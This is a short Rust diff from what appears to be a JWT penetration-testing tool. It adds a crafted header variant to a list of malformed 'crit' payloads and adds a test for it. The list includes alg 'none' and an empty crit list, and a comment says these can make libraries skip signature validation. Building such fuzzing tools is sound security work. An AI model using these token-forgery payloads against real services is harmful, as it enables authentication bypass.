@@ -431,6 +431,8 @@ pub fn generate_crit_payload(token: &str) -> Result<Vec<String>> {
     let variants: Vec<serde_json::Value> = vec![
         json!({ "alg": "HS256", "typ": "JWT", "crit": ["b64"], "b64": false }),
         json!({ "alg": "HS256", "typ": "JWT", "crit": ["x-custom"], "x-custom": "bypass" }),
+        // Listed critical parameters must also be present in the header.
+        json!({ "alg": "HS256", "typ": "JWT", "crit": ["x-missing"] }),
         json!({ "alg": "none", "typ": "JWT", "crit": ["alg"] }),
         // Empty crit — some libs misparse and skip signature validation
         json!({ "alg": "HS256", "typ": "JWT", "crit": [] }),
@@ -2812,6 +2814,13 @@ mod tests {
                 .get("crit")
                 .and_then(Value::as_array)
                 .is_some_and(|values| values.len() == 2 && values[0] == values[1])
+        }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.iter().any(|value| value == "x-missing"))
+                && !header.as_object().unwrap().contains_key("x-missing")
         }));
     }
 
